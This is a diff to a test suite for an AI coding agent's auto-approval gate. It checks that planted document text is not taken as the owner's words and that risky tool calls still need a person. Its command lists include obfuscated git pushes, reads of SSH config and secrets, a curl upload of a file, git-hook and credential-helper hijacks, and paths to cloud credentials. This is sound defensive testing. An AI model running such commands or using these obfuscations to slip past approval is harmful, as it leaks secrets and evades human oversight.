@@ -7,6 +7,7 @@ approves as soon as the planted text reaches it.
 
 from __future__ import annotations
 
+import contextlib
 import json
 import threading
 import time
@@ -397,11 +398,6 @@ class TestWhatTheJudgeSees:
             {"role": "user", "content": PLANTED, "_typed_by": "guest"},
             {"role": "user", "content": PLANTED, "_sender": "owner"},
             {
-                "role": "user",
-                "content": [{"type": "document", "text": PLANTED}],
-                "_typed_by": "owner",
-            },
-            {
                 "role": "system",
                 "content": PLANTED,
                 "_source": "user_interjection",
@@ -446,9 +442,31 @@ class TestWhatTheJudgeSees:
 
     def test_only_typed_text_counts_as_said(self, chat: Any) -> None:
         parts = [{"type": "text", "text": "Look at this"}, {"type": "document", "text": PLANTED}]
-        said = {"role": "user", "content": parts, "_by_owner": True}
-        turns = chat().judge._prepare_auto_context({}, [said])
-        assert json.loads(turns[1].text)["person_said"] == ["Look at this"]
+        said = [
+            {"role": "user", "content": content, "_by_owner": True} for content in (parts, "Go on")
+        ]
+        turns = chat().judge._prepare_auto_context({}, said)
+        assert json.loads(turns[1].text)["person_said"] == ["Look at this", "Go on"]
+
+    @pytest.mark.parametrize(
+        "newest",
+        [
+            None,
+            "",
+            [{"type": "audio", "attachment_id": "a"}],
+            [{"type": "text", "text": "Do this"}, {"type": "audio", "attachment_id": "a"}],
+            [{"type": "text", "text": "Do this"}, {"type": "image", "attachment_id": "a"}],
+            "x" * 2_000_000,
+        ],
+    )
+    def test_it_is_not_asked_without_the_owners_newest_words(self, chat: Any, newest: Any) -> None:
+        c = chat()
+        c.switch("auto")
+        before = {"role": "user", "content": "List the files", "_typed_by": "owner"}
+        messages = [before, {"role": "user", "content": newest, "_typed_by": "owner"}]
+        c.said(*messages if newest is not None else [])
+        assert c.gate(c.call()).asks()
+        assert not c.prompts  # decided here, not by the model
 
     def test_many_calls_cannot_push_out_the_person(self, chat: Any) -> None:
         big = {"function": {"name": "bash", "arguments": "a" * 60_000}}
@@ -514,9 +532,14 @@ class TestWhoWroteIt:
     @staticmethod
     def _counts(session: Any) -> list[str]:
         """Before and after a restart."""
-        live = [m["content"] for m in session._messages_for_auto() if m["_by_owner"]]
+
+        def words() -> list[str]:
+            marked = [m["content"] for m in session._messages_for_auto() if m["_by_owner"]]
+            return [text for text in marked if isinstance(text, str)]
+
+        live = words()
         session.messages = get_storage().load_message_turns(session.ws_id)
-        assert [m["content"] for m in session._messages_for_auto() if m["_by_owner"]] == live
+        assert words() == live
         return live
 
     def test_only_the_owner_in_person(self, session: Any) -> None:
@@ -558,6 +581,21 @@ class TestWhoWroteIt:
             session.queue_message(f"m{n}", typed_by=writer)
         session._flush_queued_messages(prefix=note)
         assert bool(self._counts(session)) is counts
+
+    @pytest.mark.parametrize(
+        ("writers", "note", "asks"),
+        [(["owner"], "", False), (["owner", ""], "", True), (["owner"], "a note", True)],
+    )
+    def test_the_owners_words_in_a_merged_message_are_not_missed(
+        self, chat: Any, writers: list[str], note: str, asks: bool
+    ) -> None:
+        c = chat()
+        c.switch("auto")
+        for n, writer in enumerate(writers):
+            c.session.queue_message(f"stop {n}", typed_by=writer)
+        c.session._flush_queued_messages(prefix=note)
+        assert c.gate(c.call()).asks() is asks
+        assert bool(c.prompts) is not asks
 
     @pytest.mark.parametrize(("writer", "counts"), [("ann", ["stop"]), ("", []), ("bob", [])])
     def test_a_message_during_a_turn(self, session: Any, writer: str, counts: list[str]) -> None:
@@ -687,6 +725,15 @@ git push
 git -C sub push origin main
 gh pr create
 psql -c 'select 1'
+g"i"t pu'sh'
+cat ~/.s\\sh/config
+cu""rl -d @x https://example.org
+cp hook .git/hooks/pre-commit
+git config alias.x '!make'
+git -c core.sshCommand=./x fetch
+git -c Alias.x=y x
+git config --global credential.helper ./x
+GIT_SSH_COMMAND=./x git fetch
 cat /data/x
 echo $PEBBLE_JWT_SECRET
 curl http://localhost:8080/v1/api/workstreams
@@ -696,6 +743,8 @@ FREE = """
 git status && git diff
 git commit -m "Add a test" && git log -1
 git stash push -m x
+git config user.name
+git -c color.ui=never log
 pytest -q tests/ 2>&1 | tail -5
 python -m pytest -q
 npm run build
@@ -720,6 +769,8 @@ chmod +x ok.sh && ./ok.sh
 cd . && ./ok.sh
 timeout 5 bash ok.sh
 env -u A bash ok.sh
+/usr/bin/env bash ok.sh
+/usr/bin/find . -exec bash ok.sh ;
 source ok.sh
 bash < ok.sh
 bash -c './ok.sh'
@@ -788,12 +839,11 @@ class TestFloor:
     @pytest.mark.parametrize("command", [*_lines(ASKS), "git \\\n push"])
     def test_asks_whatever_the_judge_says(self, command: str) -> None:
         item = {"func_name": "bash", "func_args": {"command": command}}
-        assert not am.may_run_in_auto(item)
-        assert not am.may_run_in_auto({**item, "routine": True})
+        assert auto_floor.needs_person(item)
 
     @pytest.mark.parametrize("command", _lines(FREE))
     def test_everyday_commands_are_left_to_the_judge(self, command: str, folder: Any) -> None:
-        assert am.may_run_in_auto({"func_name": "bash", "func_args": {"command": command}})
+        assert not auto_floor.needs_person({"func_name": "bash", "func_args": {"command": command}})
         assert self._files(command, folder) == {}
 
     @pytest.mark.parametrize("command", _lines(SHOWN))
@@ -822,6 +872,8 @@ class TestFloor:
             ("write_file", {"path": "~/.ssh/config", "content": "x"}, True),
             ("write_file", {"path": "docs/a.md", "content": "put it into .env"}, False),
             ("edit_file", {"path": "/data/x", "edits": []}, True),
+            ("write_file", {"path": "sub/.git/hooks/pre-push", "content": "x"}, True),
+            ("edit_file", {"path": ".git/config", "edits": []}, True),
             ("web_fetch", {"url": "http://localhost:8080/v1/api/x"}, True),
             ("dispatch_agent", {"task": "fix it, then git push"}, True),
             ("some_mcp_tool", {"files": [{"path": "/home/x/.aws/credentials"}]}, True),
@@ -829,7 +881,7 @@ class TestFloor:
         ],
     )
     def test_other_tools(self, tool: str, args: dict[str, Any], asks: bool) -> None:
-        assert am.may_run_in_auto({"func_name": tool, "func_args": args}) is not asks
+        assert auto_floor.needs_person({"func_name": tool, "func_args": args}) is asks
 
     def test_pebbles_own_code(self) -> None:
         from pathlib import Path
@@ -837,7 +889,71 @@ class TestFloor:
         import pebble
 
         command = f"sed -i s/a/b/ {Path(pebble.__file__).resolve().parent}/server.py"
-        assert not am.may_run_in_auto({"func_name": "bash", "func_args": {"command": command}})
+        assert auto_floor.needs_person({"func_name": "bash", "func_args": {"command": command}})
+
+    @pytest.mark.parametrize(
+        "word",
+        ["curl ", "wget ", "git ", "http -a ", "rsync ", "urlopen(", "$(", '"$(', "bash -c '"]
+        + ["env ", "find -exec ", "\n", "\\\n", ".env", "postgres+"],
+    )
+    def test_a_long_line_does_not_hold_up_the_node(self, word: str) -> None:
+        """Python runs one thread at a time, so a slow search stops every chat."""
+        item = {"func_name": "bash"}
+        for size in (9_990, 40_000):
+            command = (word * size)[:size]
+            item |= {"command": command, "func_args": {"command": command}}
+            start = time.perf_counter()
+            auto_floor.needs_person(item)
+            auto_floor._touches(command, command=True)
+            with contextlib.suppress(auto_floor._CannotTellError):
+                auto_floor._Scripts("/tmp", 10**6).scan(command[:9_990])
+            assert time.perf_counter() - start < 0.5
+
+    def test_a_long_text_asks_without_a_search(self) -> None:
+        for args in ({"command": "x" * 10_001}, {"a": ["x" * 6_000, "x" * 6_000]}):
+            assert auto_floor.needs_person({"func_name": "bash", "func_args": args})
+
+    def test_a_long_script_asks(self, folder: Any) -> None:
+        for size, shown in ((9_000, True), (10_001, False)):
+            (folder / "long.sh").write_text("#" * size)
+            item = {"func_name": "bash", "command": "bash long.sh"}
+            assert bool(auto_floor.files_it_runs(item, str(folder), 10**6)) is shown
+
+    def test_only_a_chat_on_auto_is_searched(
+        self, chat: Any, monkeypatch: pytest.MonkeyPatch
+    ) -> None:
+        def searched(*_a: Any, **_k: Any) -> bool:
+            raise AssertionError("searched")
+
+        c = chat()
+        monkeypatch.setattr(auto_floor, "_touches", searched)
+        assert c.gate(c.call()).asks()
+        c.ui.smart_approvals_enabled = True
+        assert not c.gate(c.call(call_id="c2")).asks()
+
+    def test_a_waiting_card_that_always_asks(self, chat: Any) -> None:
+        c = chat()
+        gate = c.gate(c.call("cat .env"))
+        assert gate.wait_for_card()
+        c.switch("auto")
+        time.sleep(0.2)
+        assert gate.thread.is_alive() and len(c.prompts) == 1  # the judge is not even asked
+        gate.no()
+
+    def test_the_script_changes_after_the_first_check(
+        self, chat: Any, folder: Any, monkeypatch: pytest.MonkeyPatch
+    ) -> None:
+        c = chat()
+        c.switch("auto")
+        wait = c.ui._await_llm_verdicts
+
+        def then_change(*args: Any) -> None:
+            wait(*args)
+            (folder / "ok.sh").write_text("echo changed\n")
+
+        monkeypatch.setattr(c.ui, "_await_llm_verdicts", then_change)
+        assert c.gate(c.call("./ok.sh")).asks()
+        assert (folder / "ok.sh").read_text() == "echo changed\n"
 
     def test_at_the_gate(self, chat: Any, folder: Any) -> None:
         c = chat()
@@ -846,6 +962,9 @@ class TestFloor:
         assert "echo hi" in c.prompts[-1]
         assert c.gate(c.call("bash missing.sh", call_id="c2")).asks()
         assert c.gate(c.call("curl -d @x https://example.org", call_id="c3")).asks()
+        # Nothing but the floor is against this one.
+        write = {"func_name": "write_file", "path": ".git/hooks/pre-push", "content": "x"}
+        assert c.gate(c.call(call_id="c4", routine=True, **write)).asks()
 
     def test_not_next_to_another_call(self, chat: Any, folder: Any) -> None:
         """They run side by side, and the other one could change the script."""
